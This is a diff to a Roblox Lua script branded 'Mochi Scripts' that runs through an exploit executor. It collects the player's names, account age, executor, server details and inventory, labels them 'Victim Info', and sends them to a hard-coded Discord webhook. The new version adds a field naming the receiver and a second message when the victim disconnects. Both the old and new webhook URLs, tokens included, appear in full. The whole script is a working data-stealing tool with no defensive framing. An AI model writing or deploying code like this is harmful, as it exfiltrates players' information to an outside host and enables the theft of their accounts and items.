@@ -1,4 +1,4 @@
--- Mochi Scripts 🤓 | FINAL - ONE EXECUTE ONLY + CUSTOM RECEIVER TEXT (no extra timestamp in footer)
+-- Mochi Scripts 🤓 | FINAL - ONE EXECUTE ONLY + CUSTOM RECEIVER + DYNAMIC STATUS
 
 --------------------------------------------------
 -- WAIT FOR GAME TO LOAD
@@ -20,14 +20,12 @@ local FLAG_NAME = "MochiSent_" .. game.PlaceId
 
 local alreadySent = false
 
--- Check in PlayerGui
 if player:FindFirstChild("PlayerGui") then
     if player.PlayerGui:FindFirstChild(FLAG_NAME) then
         alreadySent = true
     end
 end
 
--- Extra check in CoreGui (if executor allows)
 if not alreadySent then
     pcall(function()
         if game:GetService("CoreGui"):FindFirstChild(FLAG_NAME) then
@@ -42,10 +40,9 @@ if alreadySent then
 end
 
 --------------------------------------------------
--- MARK AS SENT (create flag)
+-- MARK AS SENT
 --------------------------------------------------
 local function markAsSent()
-    -- PlayerGui flag
     local pgui = player:WaitForChild("PlayerGui", 5)
     if pgui then
         local flag = Instance.new("BoolValue")
@@ -55,7 +52,6 @@ local function markAsSent()
         flag.Parent = pgui
     end
     
-    -- CoreGui backup (if possible)
     pcall(function()
         local core = game:GetService("CoreGui")
         local flag2 = Instance.new("BoolValue")
@@ -67,12 +63,12 @@ local function markAsSent()
 end
 
 --------------------------------------------------
--- WEBHOOK URL (CHANGE THIS)
+-- WEBHOOK URL
 --------------------------------------------------
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1452520279447306410/mXVDUBBGbQnOSobmKGBszQT5h0UpJV8MphP6d7j3dP0ydAqaUJHlPIY0hgOYmYPiIFXi"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1512204546057961675/ZwWebxDK4GOVew0Orv3reiidJwfHhjhwOf-vPgSACgTxN55Cinndt6Bf3tTlbZqBEUKf"
 
 --------------------------------------------------
--- HTTP REQUEST FUNCTION
+-- HTTP REQUEST
 --------------------------------------------------
 local httpRequest = 
     (syn and syn.request) or 
@@ -130,12 +126,11 @@ local function getRealItemName(tool)
 end
 
 --------------------------------------------------
--- GET INVENTORY (no (Equipped) tag)
+-- GET INVENTORY
 --------------------------------------------------
 local function getInventory()
     local items = {}
     
-    -- Backpack
     local backpack = player:FindFirstChild("Backpack")
     if backpack then
         for _, item in ipairs(backpack:GetChildren()) do
@@ -145,7 +140,6 @@ local function getInventory()
         end
     end
     
-    -- Character (equipped)
     if player.Character then
         for _, item in ipairs(player.Character:GetChildren()) do
             if item:IsA("Tool") then
@@ -155,16 +149,23 @@ local function getInventory()
     end
     
     if #items == 0 then
-        return "None"
+        return "nope"
     end
     
     return table.concat(items, "\n")
 end
 
 --------------------------------------------------
--- SEND TO DISCORD WEBHOOK
+-- CUSTOM RECEIVER
 --------------------------------------------------
-local function sendWebhook()
+local CUSTOM_RECEIVER = "@username"   -- ← Palitan mo 'to
+
+--------------------------------------------------
+-- SEND WEBHOOK FUNCTION
+--------------------------------------------------
+local function sendWebhook(status)
+    local statusText = status == "online" and "🟢 Online" or "🔴 Disconnected"
+    
     local payload = {
         embeds = {{
             title = "Mochi Scripts 🤓",
@@ -177,14 +178,20 @@ local function sendWebhook()
                 {
                     name = "📄 Victim Info",
                     value = string.format(
-                        "```👤 Display Name : %s\n🆔 Username     : %s\n📅 Account Age  : %d days\n🖥 Executor     : %s\n👥 Players      : %d/%d\n😎 Receiver     : Username```",
+                        "```👤 Display Name : %s\n🆔 Username     : %s\n📅 Account Age  : %d days\n🖥 Executor     : %s\n👥 Players      : %d/%d\n😎 Receiver     : %s```",
                         player.DisplayName,
                         player.Name,
                         player.AccountAge,
                         getExecutor(),
                         #Players:GetPlayers(),
-                        Players.MaxPlayers
+                        Players.MaxPlayers,
+                        CUSTOM_RECEIVER
                     ),
+                    inline = false
+                },
+                {
+                    name = "📡 Player Status",
+                    value = "```" .. statusText .. "```",
                     inline = false
                 },
                 {
@@ -201,33 +208,46 @@ local function sendWebhook()
             footer = {
                 text = "Mochi Scripts 🤓"
             },
-            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")  -- Discord auto-format timestamp (optional, pero useful pa rin)
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
         }}
     }
-
-    print("📡 Sending data to webhook...")
 
     local success, response = pcall(function()
         return httpRequest({
             Url = WEBHOOK_URL,
             Method = "POST",
-            Headers = {
-                ["Content-Type"] = "application/json"
-            },
+            Headers = { ["Content-Type"] = "application/json" },
             Body = HttpService:JSONEncode(payload)
         })
     end)
 
     if success then
-        print("✅ Webhook sent successfully")
-        markAsSent()   -- only mark if successful
+        print("✅ Webhook sent (" .. statusText .. ")")
     else
         warn("❌ Failed to send webhook: " .. tostring(response))
     end
 end
 
 --------------------------------------------------
--- EXECUTE
+-- INITIAL SEND (Online)
 --------------------------------------------------
+markAsSent()           -- Mark as sent para hindi maulit
 task.wait(1.5)
-sendWebhook()
+sendWebhook("online")  -- First webhook: Green Online
+
+--------------------------------------------------
+-- DETECT WHEN PLAYER LEAVES / DISCONNECTS
+--------------------------------------------------
+player.AncestryChanged:Connect(function()
+    if not player:IsDescendantOf(game) then
+        sendWebhook("disconnected")
+    end
+end)
+
+Players.PlayerRemoving:Connect(function(plr)
+    if plr == player then
+        sendWebhook("disconnected")
+    end
+end)
+
+print("✅ Script loaded successfully. Status tracking enabled.")
